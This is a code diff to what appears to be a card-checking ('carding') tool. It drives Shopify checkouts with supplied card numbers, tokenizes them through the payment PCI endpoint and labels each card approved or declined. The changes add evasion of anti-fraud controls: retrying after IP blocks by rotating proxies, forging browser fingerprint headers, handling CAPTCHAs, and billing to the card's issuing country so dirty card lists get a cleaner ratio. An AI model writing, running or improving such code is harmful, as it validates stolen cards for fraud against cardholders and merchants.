+    # same preflight a browser performs before tokenization.
+    for path in ("/dist/card_fields.js", "/number-ltr.html"):
+        try:
+            await client.get(f"{PCI_BASE}{path}", timeout=(CONNECT_TIMEOUT, READ_TIMEOUT))
+        except Exception:
+            pass
 
 
 async def create_pci_session(client: AsyncTLSClient, ident_signature: str,
                              card_number: str, card_name: str, month: int,
-                             year: int, cvv: str, shop_domain: str) -> str:
+                             year: int, cvv: str, shop_domain: str,
+                             pci_referer: str = "") -> str:
     if not ident_signature:
         raise StepError(Step.PCI, "missing identification signature")
 
@@ -2664,17 +2903,18 @@ async def create_pci_session(client: AsyncTLSClient, ident_signature: str,
         "content-type": "application/json",
         "origin": PCI_BASE,
         "priority": "u=1, i",
-        "referer": PCI_REFERER,
+        "referer": pci_referer or PCI_REFERER,
         "sec-fetch-dest": "empty",
         "sec-fetch-mode": "cors",
         "sec-fetch-site": "same-origin",
         "sec-fetch-storage-access": "active",
         "shopify-identification-signature": ident_signature,
+        "x-checkout-cardsink-caller-identification-signature": ident_signature,
         **client.fingerprint_headers(),
     }
     response = None
     body = ""
-    for attempt in range(2):
+    for attempt in range(3):
         response = await client.post(
             f"{PCI_BASE}/sessions",
             data=json.dumps(payload, separators=(",", ":")),
@@ -2683,8 +2923,8 @@ async def create_pci_session(client: AsyncTLSClient, ident_signature: str,
         body = (response.text or "") if response is not None else ""
         if response is not None and response.status_code == HTTP_OK:
             break
-        if response is not None and response.status_code in (403, 429, 500, 502, 503, 504) and attempt == 0:
-            await asyncio.sleep(0.3)
+        if response is not None and response.status_code in (403, 429, 500, 502, 503, 504) and attempt < 2:
+            await asyncio.sleep(0.5 * (attempt + 1))
             continue
         break
     if response is None or response.status_code != HTTP_OK:
@@ -2723,6 +2963,7 @@ async def send_submit(client: AsyncTLSClient, context: CheckoutContext, *,
         attempt_token=_attempt_token(context.checkout_token),
         checkout_url=context.checkout_url,
         is_digital=is_digital,
+        payment_method_identifier=context.payment_method_identifier,
     )
     response = None
     for attempt in range(3):
@@ -2822,14 +3063,10 @@ async def poll_receipt(client: AsyncTLSClient, context: CheckoutContext, *,
         code = info.code
         if code and info.kind in ("declined", "approved"):
             return _receipt_failure(context, info)
-        # CAPTCHA / anti-bot: the only case that is reported as a clean decline.
+        # Anti-bot gate at receipt: let the caller's handler decide the verdict
+        # (CAPTCHA -> declined, IP block -> IP_BLOCKED + retry).
         if "CAPTCHA" in str(code).upper():
-            return make_result(
-                context.card, context.shop_url, _site_name(context.shop_url),
-                CheckStatus.DECLINED, code="CARD_DECLINED",
-                response="CARD_DECLINED", amount=context.amount,
-                currency=context.currency, gateway=context.gateway, step=Step.POLL,
-            )
+            raise StepError(Step.POLL, "CAPTCHA_REQUIRED")
         last_error = _clean_text(info.best_message or "PROCESSING", 120)
 
         delay = _regex_first(body, (r'"pollDelay"\s*:\s*(\d+)',))
@@ -2857,11 +3094,12 @@ def _receipt_failure(context: CheckoutContext, info: ErrorInfo) -> CheckResult:
     elif kind == "declined":
         status, retryable = CheckStatus.DECLINED, False
     else:
-        # FailedReceipt without a machine code: the gateway did reject the
-        # payment, but we do not invent a specific decline reason for it.
-        status, code, retryable = CheckStatus.DECLINED, "", False
+        # FailedReceipt with no machine-readable code: the gateway gave us no
+        # decline reason, so we do NOT fabricate a decline. Treat as a retryable
+        # error (extraction miss / novel code), never a counted card decline.
+        status, code, retryable = CheckStatus.ERROR, "", True
 
-    code = code or "DECLINED"
+    code = code or "UNKNOWN_RECEIPT_FAILURE"
     response_text = info.best_message if info.best_message != "UNKNOWN" else code
     return make_result(
         context.card, context.shop_url, _site_name(context.shop_url),
@@ -2898,7 +3136,7 @@ async def _run_checkout(card_number: str, month: int, year: int, cvv: str,
     site = _site_name(shop_url)
 
     async with AsyncTLSClient(proxy_url=proxy_url,
-                              browser=random.choice(list(BROWSER_MAP))) as client:
+                              browser=random.choice(BROWSER_MAP)) as client:
         warm_task = asyncio.create_task(warm_pci(client))
         try:
             _title, _product_id, _handle, variant_id, variant_price = await find_cheapest_product(
@@ -2906,6 +3144,9 @@ async def _run_checkout(card_number: str, month: int, year: int, cvv: str,
 
             context = await open_checkout(client, shop_url, variant_id)
             context.card = card_entry
+            # Bill to the card's issuing country (BIN), not the store currency,
+            # when we can build an address for it. Falls back to currency.
+            context.country = _billing_country(card_entry, context.currency)
             context.variant_price = variant_price
             context.email = generate_random_email()
             _CHECK_CONTEXT.set(context)
@@ -2926,6 +3167,9 @@ async def _run_checkout(card_number: str, month: int, year: int, cvv: str,
                 provider = pick_gateway(p_body)
                 if provider:
                     context.gateway = provider
+                pmi = extract_payment_method_identifier(p_body)
+                if pmi:
+                    context.payment_method_identifier = pmi
                 context.queue_token = q_token
                 if t_amount:
                     context.amount = t_amount
@@ -2943,6 +3187,10 @@ async def _run_checkout(card_number: str, month: int, year: int, cvv: str,
                 raise StepError(Step.PROPOSAL, "proposal missing total amount")
             if context.address is None:
                 raise StepError(Step.PROPOSAL, "no shipping address for the shop country")
+            if not context.payment_method_identifier:
+                # Posting an empty/wallet paymentMethodIdentifier makes the
+                # gateway reject the method and reads as a decline. Abort instead.
+                raise StepError(Step.PROPOSAL, "no card payment method in proposal")
 
             with contextlib.suppress(asyncio.CancelledError, Exception):
                 await asyncio.wait_for(asyncio.shield(warm_task), timeout=1.5)
@@ -2951,7 +3199,8 @@ async def _run_checkout(card_number: str, month: int, year: int, cvv: str,
             card_name = f"{context.address.first_name} {context.address.last_name}"
             pci_session_id = await create_pci_session(
                 client, context.ident_signature, card_number, card_name,
-                month, year, cvv, _site_name(shop_url))
+                month, year, cvv, _site_name(shop_url),
+                pci_referer=context.pci_referer)
 
             submit_body = ""
             _retry_markers = (
@@ -2967,6 +3216,10 @@ async def _run_checkout(card_number: str, month: int, year: int, cvv: str,
                 "Order total changed",
                 "order total has changed",
                 "INVALID_ITEM_TOTAL",
+                "requested payment method not available",
+                "payment method not available",
+                "invalid payment method",
+                "invalid_payment_method",
             )
             for _attempt in range(1, max(1, TAX_RETRY_LIMIT) + 1):
                 await _pace()
@@ -2987,16 +3240,28 @@ async def _run_checkout(card_number: str, month: int, year: int, cvv: str,
                 new_total = extract_total_from_rejected(submit_body)
                 new_d_handle = extract_delivery_handle(submit_body)
                 new_s_handles = extract_signed_handles(submit_body)
+                new_pmi = extract_payment_method_identifier(submit_body)
+                if new_pmi:
+                    context.payment_method_identifier = new_pmi
 
+                payment_method_issue = any(k in low_submit for k in (
+                    "requested payment method not available",
+                    "payment method not available",
+                    "invalid payment method",
+                    "invalid_payment_method",
+                ))
                 need_renegotiate = (
                     "renegotiate" in low_submit
                     or "order total" in low_submit
                     or "proposed payments" in low_submit
+                    or "new tax line" in low_submit
+                    or "tax_new_tax" in low_submit
+                    or payment_method_issue
                     or (not new_total or new_total == total_amount)
                 )
                 if need_renegotiate:
                     try:
-                        concrete_tax = new_tax if ("totaltaxanddutyamount" in low_submit or "renegotiate" in low_submit) and new_tax else None
+                        concrete_tax = new_tax if new_tax and new_tax != "0.0" else None
                         re_body = await send_proposal(
                             client, context, queue_token=context.queue_token,
                             email=context.email, email_changed=False,
@@ -3008,15 +3273,16 @@ async def _run_checkout(card_number: str, month: int, year: int, cvv: str,
                         signed_handles = r_s_handles or signed_handles
                         if r_total:
                             total_amount = r_total
-                        if r_tax:
+                        if r_tax and r_tax != "0.0":
                             tax_amount = r_tax
                         continue
                     except Exception:
                         pass
 
-                if (not new_tax or new_tax == tax_amount) and (not new_total or new_total == total_amount):
+                effective_new_tax = new_tax if new_tax and new_tax != "0.0" else ""
+                if (not effective_new_tax or effective_new_tax == tax_amount) and (not new_total or new_total == total_amount):
                     break
-                tax_amount = new_tax or tax_amount
+                tax_amount = effective_new_tax or tax_amount
                 total_amount = new_total or total_amount
                 if new_d_handle:
                     delivery_handle = new_d_handle
@@ -3091,24 +3357,32 @@ async def run_checkout_for_card_async(shop_url: str, card_entry: str,
         msg = str(exc).lower()
         context = _current_context()
         if exc.step == Step.CARD:
-            # Card data is wrong (luhn, expiry, cvv) - the gateway was never
-            # called. This is a decline verdict, not a site failure.
-            result = make_result(card_entry, normalized_url, site,
-                                 CheckStatus.DECLINED,
-                                 code=_short_code(exc.message),
-                                 response=exc.message, step=exc.step)
-        # Only CAPTCHA_REQUIRED becomes a clean decline. Every other error is
-        # surfaced exactly as the gateway returned it — no fake CARD_DECLINED.
-        elif "captcha" in msg:
-            result = make_result(card_entry, normalized_url, site,
-                                 CheckStatus.DECLINED, code="CARD_DECLINED",
-                                 response="CARD_DECLINED",
-                                 amount=_context_amount(context),
-                                 currency=(context.currency if context else DEFAULT_CURRENCY),
-                                 gateway=(context.gateway if context else ""),
-                                 step=Step.POLL, retryable=False)
+            # Expiry is a real card state -> declined. Structural input errors
+            # (format / luhn / cvv / bad month-year) are bad DATA, not a card
+            # verdict -> error, so dirty list lines don't inflate the ratio.
+            if "expired" in exc.message.lower():
+                result = make_result(card_entry, normalized_url, site,
+                                     CheckStatus.DECLINED, code="EXPIRED_CARD",
+                                     response=exc.message, step=exc.step)
+            else:
+                result = make_result(card_entry, normalized_url, site,
+                                     CheckStatus.ERROR, code="INVALID_CARD_DATA",
+                                     response=exc.message, step=exc.step,
+                                     retryable=False)
         else:
-            result = _failure(card_entry, normalized_url, site, exc)
+            kind = _antibot_kind(str(exc))
+            cur = context.currency if context else DEFAULT_CURRENCY
+            gw = context.gateway if context else ""
+            if kind:
+                # CAPTCHA or IP/edge block -> retryable error (rotate proxy),
+                # never a counted card decline.
+                code = "CAPTCHA_REQUIRED" if kind == "captcha" else "IP_BLOCKED"
+                result = make_result(card_entry, normalized_url, site,
+                                     CheckStatus.ERROR, code=code, response=code,
+                                     amount=_context_amount(context), currency=cur,
+                                     gateway=gw, step=exc.step, retryable=True)
+            else:
+                result = _failure(card_entry, normalized_url, site, exc)
     except (asyncio.TimeoutError, TimeoutError):
         result = _failure(card_entry, normalized_url, site, StepError(
             Step.TIMEOUT, f"checkout deadline {CHECKOUT_DEADLINE:.0f}s exceeded",
@@ -3186,7 +3460,7 @@ class Settings:
 
     @classmethod
     def load(cls) -> "Settings":
-        checkout_deadline = _env_float("CHECKOUT_DEADLINE", 35.0)
+        checkout_deadline = _env_float("CHECKOUT_DEADLINE", 60.0)
         return cls(
             # One port, one precedence order. CHECKER_PORT wins over PORT so a
             # supervisor can pin it without fighting the platform default.
@@ -3229,7 +3503,7 @@ INFRA_MARKERS = (
 )
 
 # Codes that can be re-run without losing anything.
-RETRY_CODES = RETRYABLE_CODES | {"CAPTCHA_REQUIRED"}
+RETRY_CODES = RETRYABLE_CODES | {"IP_BLOCKED", "CAPTCHA_REQUIRED"}
 
 
 
